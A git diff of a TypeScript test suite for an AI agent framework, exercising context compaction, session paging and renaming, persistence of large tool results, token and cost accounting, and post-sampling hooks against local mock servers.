@@ -4,6 +4,7 @@ import fs from 'fs'
 import path from 'path'
 import os from 'os'
 import { readJson, writeJson, sanitizeSessionId } from './store/io'
+import { dispatch } from './router'
 import { mergeConfig } from './store/config'
 import {
   saveMessages,
@@ -11,12 +12,9 @@ import {
   getMemoryUsage,
   listSessions,
   deleteSession,
+  renameSession,
 } from './store/memory'
-import {
-  loadSkillsFromDir,
-  matchTriggers,
-  _parseSimpleYaml,
-} from './skills/manager'
+import { loadSkillsFromDir, matchTriggers, _parseSimpleYaml, buildSystemPrompt } from './skills/manager'
 import { setWorkspace, executeToolCall as syncExec } from './tools/workspace'
 import {
   executeToolCall as registryExec,
@@ -27,9 +25,32 @@ import {
   executeToolCall,
 } from './tools/registry'
 import { listProviders, getProviderInfo } from './models/providers'
-import { recordUsage, getUsage } from './models/usage'
+import { recordUsage, getUsage, recordSessionUsage, resetSessionUsage, loadSessionUsage, getSessionUsage } from './models/usage'
 import { getLLM } from './models/llm'
-import { extractChoices } from './chat'
+import type { LLMUsage } from './models/llm'
+import { saveSessionUsage } from './store/session'
+import { searchSessions, clearSearchIndex } from './store/search'
+import { syncSkillTools } from './tools/skill-tool'
+import { setSkillLLMConfig } from './tools/skill-tool'
+import {
+  setMemdirDir,
+  addMemory,
+  deleteMemory,
+  readIndexLines,
+  listMemories,
+  readMemoryText,
+  recallMemories,
+  buildMemoryInjection,
+} from './store/memdir'
+import {
+  registerPostSamplingHook,
+  clearPostSamplingHooks,
+  runPostSamplingHooks,
+  getPostSamplingHooks,
+} from './hooks/postSamplingHooks'
+import type { PostSamplingHookContext } from './types'
+import { extractChoices, streamChat } from './chat'
+import { buildChatConfig } from './chat-config'
 import { truncateHead, truncateTail } from './truncate'
 import {
   executeToolBatch,
@@ -44,12 +65,15 @@ import { agentGetStatusTool, agentCancelTool, getBgAgent } from './tools/agent-t
 import { McpClient } from './tools/mcp-client'
 import { registerExternalServer, resetMcpForTest, isMcpTool, parseMcpToolName, waitForMcpTools } from './tools/mcp'
 import { TurnAgent, withRetry, retryBackoffMs, isRetryableError } from './agent'
+import { runForkedAgent } from './forked-agent'
 import {
   createCompactor,
   findCutPoint,
   resolveContextWindow,
   isContextLengthError,
   collectFileAttachments,
+  microCompact,
+  buildInjection,
 } from './store/compaction'
 import {
   PermissionManager,
@@ -63,6 +87,8 @@ import {
   createPlanModeState,
   defaultPlanAdapter,
   savePlanFile,
+  loadPlanFile,
+  parseAllowedPrompts,
   getSessionPlanState,
   releasePlanState,
 } from './tools/plan-mode'
@@ -75,7 +101,9 @@ import {
   clearActiveTurn,
   getResumeStatus,
   readSessionFile,
+  readSessionMeta,
   sessionPath,
+  savePermissionMode,
 } from './store/session'
 import type { TurnMessage, PermissionMode, ToolDef } from './types'
 import http from 'http'
@@ -392,8 +420,13 @@ async function main(): Promise<void> {
   const agent = new TurnAgent(agentOpts())
   const msgs1 = await agent.prompt('hello')
   assert(
-    msgs1.length === 2 && msgs1[0].role === 'user' && msgs1[1].role === 'assistant' && msgs1[1].content === 'hi',
-    'prompt 一轮：user + assistant'
+    msgs1.length === 3 &&
+      (msgs1[0] as { role: string }).role === 'system' &&
+      msgs1[0].content === 'sys' &&
+      msgs1[1].role === 'user' &&
+      msgs1[2].role === 'assistant' &&
+      msgs1[2].content === 'hi',
+    'prompt 一轮：system（注入）+ user + assistant'
   )
   agent.steer('steer-msg')
   const msgs2 = await agent.prompt('second')
@@ -814,7 +847,7 @@ async function main(): Promise<void> {
     agentOpts({ base_url: agent5Url, agentTool: true, planMode: true, permissions: new PermissionManager(permOpts({ requestTimeoutMs: 2000 })) })
   )
   const m5 = await agent5.prompt('hello')
-  assert(m5.length === 2 && m5[1].role === 'assistant', 'TurnAgent 注入 agent/plan 工具后正常一轮')
+  assert(m5.length === 3 && (m5[0] as { role: string }).role === 'system' && m5[2].role === 'assistant', 'TurnAgent 注入 agent/plan 工具后正常一轮（system 注入）')
   await new Promise<void>((r) => agent5Server.close(() => r()))
   try {
     fs.rmSync(subWsDir, { recursive: true })
@@ -919,7 +952,7 @@ async function main(): Promise<void> {
     bigT,
     new AbortController().signal
   )
-  assert(bigFinal.result.includes('[output persisted]'), 'maxResultSizeChars 超限结果落盘为预览+路径')
+  assert(bigFinal.result.includes('<persisted-output>'), 'maxResultSizeChars 超限结果落盘为预览+路径')
 
   // [23] 阶段 1：工具升级（只读判定 / 分片 / mtime 陈旧拒绝 / replace_all）
   console.log('\n[23] 阶段 1 工具升级')
@@ -1010,18 +1043,1381 @@ async function main(): Promise<void> {
   assert(mtools.length === 2 && mtools[0].name === 'echo', 'mock tools/list')
   registerExternalServer('mock', mc2)
   await waitForMcpTools('mock', 2)
-  const [me1, me1Ok] = await executeToolCall({ name: 'mcp__mock__echo', args: { text: 't1' } })
-  assert(me1Ok && me1.includes('echo:t1'), 'mcp__mock__echo')
-  const [ma1, ma1Ok] = await executeToolCall({ name: 'mcp__mock__add', args: { a: 1, b: 4 } })
-  assert(ma1Ok && ma1.includes('sum:5'), 'mcp__mock__add')
+  const [me1, me1Ok] = await executeToolCall({ name: 'mcp-mock-echo', args: { text: 't1' } })
+  assert(me1Ok && me1.includes('echo:t1'), 'mcp-mock-echo')
+  const [ma1, ma1Ok] = await executeToolCall({ name: 'mcp-mock-add', args: { a: 1, b: 4 } })
+  assert(ma1Ok && ma1.includes('sum:5'), 'mcp-mock-add')
   const [ml1, ml1Ok] = await executeToolCall({ name: 'mcp_list_resources', args: { server: 'mock' } })
   assert(ml1Ok && ml1.includes('memory://greeting'), 'mcp_list_resources server 过滤')
   const [mr1, mr1Ok] = await executeToolCall({ name: 'mcp_read_resource', args: { server: 'mock', uri: 'memory://greeting' } })
   assert(mr1Ok && mr1.includes('hello from mock mcp'), 'mcp_read_resource')
   const [mr2, mr2Ok] = await executeToolCall({ name: 'mcp_read_resource', args: { uri: 'x' } })
   assert(!mr2Ok && mr2.includes('server 必填'), 'mcp_read_resource 缺 server 拒绝')
-  assert(isMcpTool('mcp__a__b') && !isMcpTool('bash'), 'isMcpTool')
+  assert(isMcpTool('mcp-a-b') && !isMcpTool('bash'), 'isMcpTool')
   resetMcpForTest()
+
+  // [28] T0.2a/T0.2d 端到端：buildChatConfig 装配 → streamChat → 压缩链路真实触发
+  console.log('\n[28] 端到端上下文压缩链路')
+  const e2eServer = http.createServer((req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'ok' }, finish_reason: null }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+    res.end()
+  })
+  await new Promise<void>((r) => e2eServer.listen(0, '127.0.0.1', r))
+  const e2eUrl = `http://127.0.0.1:${(e2eServer.address() as { port: number }).port}`
+  const e2eConfig = buildChatConfig({
+    provider: 'openai',
+    base_url: e2eUrl,
+    api_key: 'mock',
+    model: 'mock-model',
+    contextWindow: 1024,
+  })
+  assert(typeof e2eConfig.maybeCompact === 'function' && e2eConfig.contextWindow === 1024, '装配压缩器（显式窗口 1024）')
+  const e2eSid = 'e2e-compact-' + Date.now()
+  const e2eTypes: string[] = []
+  for await (const evt of streamChat('x'.repeat(100_000), e2eSid, e2eConfig, new AbortController().signal)) {
+    e2eTypes.push(evt.type)
+  }
+  assert(e2eTypes.includes('compact'), '长消息 → 循环顶部压缩触发 compact 事件')
+  assert(e2eTypes.includes('done'), '压缩后流正常完成')
+  const e2eFile = sessionPath(e2eSid)
+  if (fs.existsSync(e2eFile)) fs.rmSync(e2eFile, { force: true })
+  await new Promise<void>((r) => e2eServer.close(() => r()))
+
+  // 413 反应式路径：首次请求 413 → maybeCompact 强压 → 重试成功
+  // 预写 25×4000 字符长历史（约 25K token）：
+  // - contextWindow 100K → 顶部压缩阈值 83.6K token，历史未超限 → 不触发循环顶部压缩
+  // - 413 强压（tokens=MAX）→ findCutPoint 保留段 20K token → 摘要成功 → 重试命中第二次 200
+  let r413Calls = 0
+  const r413Server = http.createServer((req, res) => {
+    r413Calls++
+    if (r413Calls === 1) {
+      res.writeHead(413, { 'Content-Type': 'application/json' })
+      res.end(JSON.stringify({ error: { message: '413 Request too large: context length exceeded' } }))
+      return
+    }
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'ok' }, finish_reason: null }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+    res.end()
+  })
+  await new Promise<void>((r) => r413Server.listen(0, '127.0.0.1', r))
+  const r413Url = `http://127.0.0.1:${(r413Server.address() as { port: number }).port}`
+  const r413Config = buildChatConfig({
+    provider: 'openai',
+    base_url: r413Url,
+    api_key: 'mock',
+    model: 'mock-model',
+    contextWindow: 100_000,
+    memory_mode: 'on',
+  })
+  const r413Sid = 'r413-' + Date.now()
+  const r413History: { role: 'user' | 'assistant'; content: string }[] = []
+  for (let i = 0; i < 25; i++) {
+    r413History.push(
+      { role: 'user', content: `user-${i} ` + 'y'.repeat(4000) },
+      { role: 'assistant', content: `assistant-${i} ` + 'z'.repeat(4000) }
+    )
+  }
+  saveMessages(r413Sid, r413History)
+  const r413Types: string[] = []
+  for await (const evt of streamChat('hello', r413Sid, r413Config, new AbortController().signal)) {
+    r413Types.push(evt.type)
+  }
+  assert(r413Types.includes('done') && !r413Types.includes('error'), '413 响应 → 反应式压缩后重试成功')
+  assert(r413Calls === 3, '恰好重试一次（413 + 压缩摘要 + 重试成功 = 3 次调用）')
+  assert(!r413Types.includes('compact'), '走 413 反应式路径（非循环顶部压缩）')
+  const r413File = sessionPath(r413Sid)
+  if (fs.existsSync(r413File)) fs.rmSync(r413File, { force: true })
+  await new Promise<void>((r) => r413Server.close(() => r()))
+
+  // [29] T0.5 memory_turns 轮数截取：历史按最近 N 轮进上下文，更早轮次被截断
+  console.log('\n[29] memory_turns 轮数截取')
+  // eslint-disable-next-line @typescript-eslint/no-explicit-any
+  let mtBody: any = null
+  const mtServer = http.createServer((req, res) => {
+    let body = ''
+    req.on('data', (c) => (body += c))
+    req.on('end', () => {
+      try {
+        mtBody = JSON.parse(body) as { messages?: Array<{ role: string; content?: string }> }
+      } catch {
+        /* 忽略解析失败 */
+      }
+      res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+      res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'ok' }, finish_reason: null }] }) + '\n\n')
+      res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+      res.end()
+    })
+  })
+  await new Promise<void>((r) => mtServer.listen(0, '127.0.0.1', r))
+  const mtUrl = `http://127.0.0.1:${(mtServer.address() as { port: number }).port}`
+  const mtSid = 'mt-turns-' + Date.now()
+  const mtHistory: { role: 'user' | 'assistant'; content: string }[] = []
+  for (let i = 0; i < 5; i++) {
+    mtHistory.push({ role: 'user', content: `turn-${i}-q` }, { role: 'assistant', content: `turn-${i}-a` })
+  }
+  saveMessages(mtSid, mtHistory)
+  const mtConfig = buildChatConfig({
+    provider: 'openai',
+    base_url: mtUrl,
+    api_key: 'mock',
+    model: 'mock-model',
+    contextWindow: 100_000,
+    memory_mode: 'on',
+    memory_turns: 2,
+  })
+  for await (const _evt of streamChat('current-q', mtSid, mtConfig, new AbortController().signal)) {
+    /* 消费事件 */
+  }
+  const mtMsgs: Array<{ role: string; content?: string }> = mtBody?.messages ?? []
+  const mtUsers = mtMsgs.filter((m) => m.role === 'user')
+  assert(mtUsers.length === 3, 'memory_turns=2 → 最近 2 轮 + 当前问题 = 3 条 user 消息')
+  assert(!mtMsgs.some((m) => String(m.content || '').startsWith('turn-0')), '更早轮次（turn-0）被截断')
+  const mtFile = sessionPath(mtSid)
+  if (fs.existsSync(mtFile)) fs.rmSync(mtFile, { force: true })
+  await new Promise<void>((r) => mtServer.close(() => r()))
+
+  // [30] T0.6 会话列表分页 + 重命名（listSessions limit/offset、renameSession、REST 端点）
+  console.log('\n[30] 会话列表分页与重命名')
+  const pageSids: string[] = []
+  for (let i = 0; i < 4; i++) {
+    const sid = `t60-page-${Date.now()}-${i}`
+    saveMessages(sid, [{ role: 'user', content: `page-${i}` }])
+    pageSids.push(sid)
+  }
+  const allSessions = listSessions(0, 0)
+  assert(allSessions.length >= 4, 'limit≤0 → 全量列表（≥ 4 条自建会话）')
+  const page1 = listSessions(3, 0)
+  assert(page1.length === 3, 'listSessions 第一页满 3 条')
+  const collectedIds: string[] = []
+  for (let off = 0; off < allSessions.length; off += 3) {
+    collectedIds.push(...listSessions(3, off).map((s) => s.id))
+  }
+  assert(collectedIds.length === allSessions.length, '分页迭代拼回全量（无遗漏无重复）')
+  const dup = listSessions(10, 10)
+  assert(dup.length === Math.max(0, allSessions.length - 10), 'offset 超出时返回空页')
+  const rid = `t60-ren-${Date.now()}`
+  saveMessages(rid, [{ role: 'user', content: 'x' }])
+  const newName = `t60-newname-${Date.now()}`
+  const renamed = renameSession(rid, newName)
+  assert(renamed === newName && fs.existsSync(sessionPath(newName)) && !fs.existsSync(sessionPath(rid)), 'renameSession 改名成功且旧文件消失')
+  const conflict = renameSession(newName, newName)
+  assert(conflict === newName, '同名重命名幂等返回当前 id')
+  const rR1 = await dispatch({
+    method: 'POST',
+    path: '/api/sessions/rename',
+    query: {},
+    body: { session_id: newName, new_name: `t60-n2-${Date.now()}` },
+  })
+  const rR1d = rR1.data as { ok: boolean; session_id: string }
+  assert(rR1d.ok === true && typeof rR1d.session_id === 'string', 'REST 端点 POST /api/sessions/rename 生效')
+  const rR2Target = `t60-target-${Date.now()}`
+  saveMessages(rR2Target, [{ role: 'user', content: 't' }])
+  const rR2 = await dispatch({
+    method: 'POST',
+    path: '/api/sessions/rename',
+    query: {},
+    body: { session_id: rR1d.session_id, new_name: rR2Target },
+  })
+  assert((rR2.data as { ok: boolean }).ok === false, '目标会话已存在 → 重命名被拒绝')
+  assert(fs.existsSync(sessionPath(rR1d.session_id)), '重命名失败后原会话保留')
+  for (const sid of pageSids) {
+    if (fs.existsSync(sessionPath(sid))) fs.rmSync(sessionPath(sid), { force: true })
+  }
+  for (const sid of [newName, rR1d.session_id, rR2Target]) {
+    if (fs.existsSync(sessionPath(sid))) fs.rmSync(sessionPath(sid), { force: true })
+  }
+
+  // [31] T1.1 大工具结果落盘留指针：<persisted-output> 标记 + 工作区内落盘 + 幂等 + 按需读回
+  console.log('\n[31] 大工具结果落盘留指针')
+  const bigWorkDir = path.join(tmpDir, 'ws-t11')
+  fs.mkdirSync(bigWorkDir, { recursive: true })
+  setWorkspace(bigWorkDir)
+  const bigResult = 'A'.repeat(60_000)
+  const persistT: ToolDef = { name: '_t_persist', description: 'p', parameters: {}, invoke: () => bigResult }
+  const pf1 = await finalizeExecutedToolCall(
+    { kind: 'executed', result: bigResult, isError: false, terminate: false },
+    { id: 't11call1', name: '_t_persist', args: {} },
+    { messages: [] },
+    { tools: [persistT] },
+    persistT,
+    new AbortController().signal
+  )
+  assert(
+    pf1.result.startsWith('<persisted-output>') &&
+      pf1.result.includes('Output too large (60000 chars)') &&
+      pf1.result.includes('...[preview truncated]'),
+    '落盘指针格式：标记 + 全量字符数 + 预览截断后缀'
+  )
+  const refMatch = /saved to: ([^\n]+)/.exec(pf1.result)
+  assert(!!refMatch && refMatch[1].startsWith('.moe-agent/tool-results/'), '指针为工作区内相对路径')
+  const persistedFull = path.join(bigWorkDir, refMatch![1].replace(/\//g, path.sep))
+  assert(
+    fs.existsSync(persistedFull) && fs.readFileSync(persistedFull, 'utf-8') === bigResult,
+    '落盘文件为全量输出'
+  )
+  const persistMtime = fs.statSync(persistedFull).mtimeMs
+  const pf2 = await finalizeExecutedToolCall(
+    { kind: 'executed', result: bigResult, isError: false, terminate: false },
+    { id: 't11call1', name: '_t_persist', args: {} },
+    { messages: [] },
+    { tools: [persistT] },
+    persistT,
+    new AbortController().signal
+  )
+  assert(
+    pf2.result.includes('<persisted-output>') && fs.statSync(persistedFull).mtimeMs === persistMtime,
+    '同 toolCallId 重放不重复写盘（幂等，mtime 不变）'
+  )
+  const defaultT: ToolDef = { name: '_t_default', description: 'd', parameters: {}, invoke: () => bigResult }
+  const pf3 = await finalizeExecutedToolCall(
+    { kind: 'executed', result: bigResult, isError: false, terminate: false },
+    { id: 't11call3', name: '_t_default', args: {} },
+    { messages: [] },
+    { tools: [defaultT] },
+    defaultT,
+    new AbortController().signal
+  )
+  assert(pf3.result.includes('<persisted-output>'), '未声明 maxResultSizeChars 的工具默认 50k 阈值触发落盘')
+  const readBackRes = await registryExec({ name: 'read_file', args: { path: refMatch![1] } })
+  assert(readBackRes[1] && String(readBackRes[0]).startsWith('A'), 'read_file 按指针读回落盘文件（按需读回打通）')
+
+  // [32] T1.2 会话级成本追踪：真实 usage 提取（OpenAI/Anthropic）+ 记账累加 + 成本 + 防串号 + 持久化 + done 事件
+  console.log('\n[32] 会话级成本追踪')
+  // (1) OpenAI 顶层 usage 帧提取（choices 为空帧，兼容 choices[0].usage）
+  const oaiUsageServer = http.createServer((_req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'hi' }, finish_reason: null }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+    res.write(
+      'data: ' +
+        JSON.stringify({
+          usage: { prompt_tokens: 100, completion_tokens: 25, total_tokens: 125, prompt_tokens_details: { cached_tokens: 40 } },
+          choices: [],
+        }) +
+        '\n\n'
+    )
+    res.end()
+  })
+  await new Promise<void>((r) => oaiUsageServer.listen(0, '127.0.0.1', r))
+  const oaiUsageUrl = `http://127.0.0.1:${(oaiUsageServer.address() as { port: number }).port}`
+  const oaiLlm = getLLM({ provider: 'openai', base_url: oaiUsageUrl, api_key: 'mock', model: 'gpt-4o', temperature: 0 })
+  let oaiUsage: LLMUsage | undefined
+  for await (const ev of oaiLlm.astream([{ role: 'user', content: 'x' }])) {
+    if (ev.type === 'complete') oaiUsage = ev.usage
+  }
+  assert(
+    oaiUsage?.promptTokens === 100 && oaiUsage.completionTokens === 25 && oaiUsage.cacheReadTokens === 40,
+    'OpenAI 顶层 usage 帧提取（含 cached_tokens）'
+  )
+  await new Promise<void>((r) => oaiUsageServer.close(() => r()))
+  // (2) Anthropic message_delta.message.usage 提取
+  const anthUsageServer = http.createServer((_req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write('data: ' + JSON.stringify({ type: 'message_start', message: { id: 'm1' } }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ type: 'content_block_start', index: 0, content_block: { type: 'text' } }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ type: 'content_block_delta', index: 0, delta: { type: 'text_delta', text: 'ok' } }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ type: 'content_block_stop', index: 0 }) + '\n\n')
+    res.write(
+      'data: ' +
+        JSON.stringify({
+          type: 'message_delta',
+          delta: { stop_reason: 'end_turn' },
+          usage: { output_tokens: 30 },
+          message: { id: 'm1', usage: { input_tokens: 200, output_tokens: 30, cache_creation_input_tokens: 50, cache_read_input_tokens: 10 } },
+        }) +
+        '\n\n'
+    )
+    res.write('data: ' + JSON.stringify({ type: 'message_stop' }) + '\n\n')
+    res.end()
+  })
+  await new Promise<void>((r) => anthUsageServer.listen(0, '127.0.0.1', r))
+  const anthUsageUrl = `http://127.0.0.1:${(anthUsageServer.address() as { port: number }).port}`
+  const anthLlm = getLLM({ provider: 'anthropic', base_url: anthUsageUrl, api_key: 'mock', model: 'claude-sonnet-4', temperature: 0 })
+  let anthUsage: LLMUsage | undefined
+  for await (const ev of anthLlm.astream([{ role: 'user', content: 'x' }])) {
+    if (ev.type === 'complete') anthUsage = ev.usage
+  }
+  assert(
+    anthUsage?.promptTokens === 200 &&
+      anthUsage.completionTokens === 30 &&
+      anthUsage.cacheReadTokens === 10 &&
+      anthUsage.cacheWriteTokens === 50,
+    'Anthropic message_delta usage 提取（含 cache 读写拆分）'
+  )
+  await new Promise<void>((r) => anthUsageServer.close(() => r()))
+  // (3) 记账累加 + 成本（gpt-4o：2.5/10 每百万；cacheRead 缺省 input×0.1=0.25）
+  resetSessionUsage()
+  recordSessionUsage('t32a', 'gpt-4o', { promptTokens: 1000, completionTokens: 2000 })
+  const u2 = recordSessionUsage('t32a', 'gpt-4o', { promptTokens: 500, completionTokens: 500, cacheReadTokens: 500 })
+  assert(
+    u2.requests === 2 && u2.inputTokens === 1500 && u2.outputTokens === 2500 && u2.cacheReadTokens === 500,
+    '同会话多次记账累加'
+  )
+  const expectCost = 1500 / 1e6 * 2.5 + 2500 / 1e6 * 10 + 500 / 1e6 * 0.25
+  assert(Math.abs(u2.costUsd - expectCost) < 1e-9, '成本按单价实时累加（input/output/cache 拆分）')
+  const unknownU = recordSessionUsage('t32b', 'weird-model-x', { promptTokens: 1000, completionTokens: 1000 })
+  assert(unknownU.costUsd === 0 && unknownU.inputTokens === 1000, '未收录模型成本 0，tokens 照记')
+  // (4) 持久化 + 防串号（lastSessionId 匹配才恢复）
+  const t32Sid = 't32-' + Date.now()
+  saveSessionUsage(t32Sid, u2)
+  const disk = readSessionFile(t32Sid)
+  assert(disk.usage?.sessionId === t32Sid && disk.usage.inputTokens === 1500, 'saveSessionUsage 落盘')
+  resetSessionUsage()
+  const restored = loadSessionUsage(t32Sid, disk.usage)
+  assert(restored?.requests === 2 && restored.costUsd === u2.costUsd, '同 id 恢复成功')
+  resetSessionUsage()
+  const wrongId = loadSessionUsage('other-sid', disk.usage)
+  assert(wrongId === undefined && getSessionUsage('other-sid') === undefined, 'sessionId 不匹配 → 丢弃不串号')
+  saveMessages(t32Sid, [{ role: 'user', content: 'x' }, { role: 'assistant', content: 'y' }])
+  const afterSave = readSessionFile(t32Sid)
+  assert(afterSave.usage?.sessionId === t32Sid, 'saveMessages 结构化重写保留 usage 字段')
+  fs.rmSync(sessionPath(t32Sid), { force: true })
+  // (5) 改名后 usage.sessionId 跟随更新
+  const t32R = 't32r-' + Date.now()
+  saveMessages(t32R, [{ role: 'user', content: 'x' }])
+  saveSessionUsage(t32R, {
+    sessionId: t32R,
+    model: 'gpt-4o',
+    requests: 3,
+    inputTokens: 100,
+    outputTokens: 200,
+    cacheReadTokens: 0,
+    cacheWriteTokens: 0,
+    costUsd: 0.001,
+    updatedAt: new Date().toISOString(),
+  })
+  const t32New = renameSession(t32R, 't32-renamed-' + Date.now())
+  assert(!!t32New && t32New !== t32R, 'rename 成功')
+  const renamedFile = readSessionFile(t32New!)
+  assert(renamedFile.usage?.sessionId === t32New && renamedFile.usage.requests === 3, '改名后 usage.sessionId 跟随更新')
+  fs.rmSync(sessionPath(t32New!), { force: true })
+  // (6) 端到端：streamChat done 事件携带真实 usage + 落盘
+  const t32e2eServer = http.createServer((_req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'answer' }, finish_reason: null }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ usage: { prompt_tokens: 77, completion_tokens: 13, total_tokens: 90 }, choices: [] }) + '\n\n')
+    res.end()
+  })
+  await new Promise<void>((r) => t32e2eServer.listen(0, '127.0.0.1', r))
+  const t32e2eUrl = `http://127.0.0.1:${(t32e2eServer.address() as { port: number }).port}`
+  const t32e2eSid = 't32e2e-' + Date.now()
+  const t32e2eConfig = buildChatConfig({
+    provider: 'openai',
+    base_url: t32e2eUrl,
+    api_key: 'mock',
+    model: 'mock-model',
+    contextWindow: 100_000,
+    memory_mode: 'on',
+  })
+  let t32DoneUsage: unknown = null
+  for await (const evt of streamChat('usage-q', t32e2eSid, t32e2eConfig, new AbortController().signal)) {
+    if (evt.type === 'done') t32DoneUsage = evt.usage
+  }
+  const du = t32DoneUsage as { total_tokens: number; input_tokens: number; output_tokens: number; requests: number; cost_usd: number } | null
+  assert(
+    !!du && du.total_tokens === 90 && du.input_tokens === 77 && du.output_tokens === 13 && du.requests === 1,
+    'done 事件携带真实 usage（非字符估算）'
+  )
+  assert(du!.cost_usd === 0, '未收录模型 mock-model → 成本 0（tokens 照记）')
+  const t32File = readSessionFile(t32e2eSid)
+  assert(t32File.usage?.sessionId === t32e2eSid && t32File.usage.inputTokens === 77, '端到端 usage 落盘到会话文件')
+  fs.rmSync(sessionPath(t32e2eSid), { force: true })
+  await new Promise<void>((r) => t32e2eServer.close(() => r()))
+
+  // [33] T1.3 Post-sampling Hook：注册表 + 每轮采样触发 + 错误隔离 + 双链路（streamChat / TurnAgent）
+  console.log('\n[33] Post-sampling Hook')
+  clearPostSamplingHooks()
+  assert(getPostSamplingHooks().length === 0, '注册表初始为空')
+  // (1) 直接调用：按注册序执行 + 抛错 hook 错误隔离（不影响后续与主调用方）
+  const hookOrder: string[] = []
+  registerPostSamplingHook(() => {
+    hookOrder.push('a')
+  })
+  registerPostSamplingHook(() => {
+    hookOrder.push('b')
+  })
+  registerPostSamplingHook(() => {
+    throw new Error('hook boom')
+  })
+  registerPostSamplingHook(() => {
+    hookOrder.push('c')
+  })
+  const probeCtx: PostSamplingHookContext = {
+    sessionId: 'probe',
+    model: 'm',
+    messages: [],
+    assistantMessage: { role: 'assistant', content: 'x' },
+    stopReason: 'stop',
+    turnCount: 1,
+  }
+  let probeThrew = false
+  try {
+    await runPostSamplingHooks(probeCtx)
+  } catch (_e) {
+    probeThrew = true
+  }
+  assert(hookOrder.join('') === 'abc' && !probeThrew, 'hook 按注册序执行；抛错 hook 被隔离不影响其余')
+  // (2) streamChat 端到端：单轮采样触发 1 次，ctx 携带真实数据（含 T1.2 usage）
+  clearPostSamplingHooks()
+  const psHooks: string[] = []
+  registerPostSamplingHook((ctx) => {
+    psHooks.push(`${ctx.sessionId}|${ctx.model}|${ctx.stopReason}|${ctx.turnCount}|${ctx.assistantMessage.content}|${ctx.usage?.promptTokens ?? 'no'}`)
+  })
+  const psServer = http.createServer((_req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'hi-there' }, finish_reason: null }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ usage: { prompt_tokens: 111, completion_tokens: 22, total_tokens: 133 }, choices: [] }) + '\n\n')
+    res.end()
+  })
+  await new Promise<void>((r) => psServer.listen(0, '127.0.0.1', r))
+  const psUrl = `http://127.0.0.1:${(psServer.address() as { port: number }).port}`
+  const psSid = 't33-' + Date.now()
+  const psConfig = buildChatConfig({
+    provider: 'openai',
+    base_url: psUrl,
+    api_key: 'mock',
+    model: 'gpt-4o',
+    contextWindow: 100_000,
+    memory_mode: 'on',
+  })
+  for await (const _evt of streamChat('ps-q', psSid, psConfig, new AbortController().signal)) {
+    /* 消费事件 */
+  }
+  assert(psHooks.length === 1, '单轮单采样 → hook 恰好触发 1 次')
+  assert(
+    psHooks[0] === `${psSid}|gpt-4o|stop|1|hi-there|111`,
+    'hook ctx：sessionId/model/stopReason/turnCount/content/usage 均为真实值'
+  )
+  if (fs.existsSync(sessionPath(psSid))) fs.rmSync(sessionPath(psSid), { force: true })
+  await new Promise<void>((r) => psServer.close(() => r()))
+  // (3) 工具调用轮同样触发：两轮采样（tool_calls → 工具执行 → 完成）
+  clearPostSamplingHooks()
+  const psHooks2: string[] = []
+  registerPostSamplingHook((ctx) => {
+    psHooks2.push(`${ctx.stopReason}|${ctx.assistantMessage.content || ''}`)
+  })
+  const psServer2 = http.createServer((req, res) => {
+    let body = ''
+    req.on('data', (c) => (body += c))
+    req.on('end', () => {
+      const n = (JSON.parse(body || '{}') as { messages?: unknown[] }).messages?.length ?? 0
+      res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+      if (n <= 2) {
+        // 首次（只有 system+user）：返回 tool_calls
+        res.write(
+          'data: ' +
+            JSON.stringify({
+              choices: [
+                {
+                  index: 0,
+                  delta: { tool_calls: [{ index: 0, id: 'call_1', function: { name: 'read_file', arguments: '{"path":"a.txt"}' } }] },
+                  finish_reason: 'tool_calls',
+                },
+              ],
+            }) +
+            '\n\n'
+        )
+      } else {
+        res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'done' }, finish_reason: null }] }) + '\n\n')
+        res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+      }
+      res.end()
+    })
+  })
+  await new Promise<void>((r) => psServer2.listen(0, '127.0.0.1', r))
+  const psUrl2 = `http://127.0.0.1:${(psServer2.address() as { port: number }).port}`
+  const psConfig2 = buildChatConfig({
+    provider: 'openai',
+    base_url: psUrl2,
+    api_key: 'mock',
+    model: 'gpt-4o',
+    contextWindow: 100_000,
+    memory_mode: 'on',
+  })
+  const ps2Sid = 't33b-' + Date.now()
+  for await (const _evt of streamChat('ps2-q', ps2Sid, psConfig2, new AbortController().signal)) {
+    /* 消费事件 */
+  }
+  assert(psHooks2.length === 2, '工具调用轮与完成轮各触发 1 次 hook（共 2 次采样）')
+  assert(psHooks2[0]?.startsWith('tool_calls|') && psHooks2[1]?.startsWith('stop|done'), 'hook 轮序：tool_calls 轮先于完成轮')
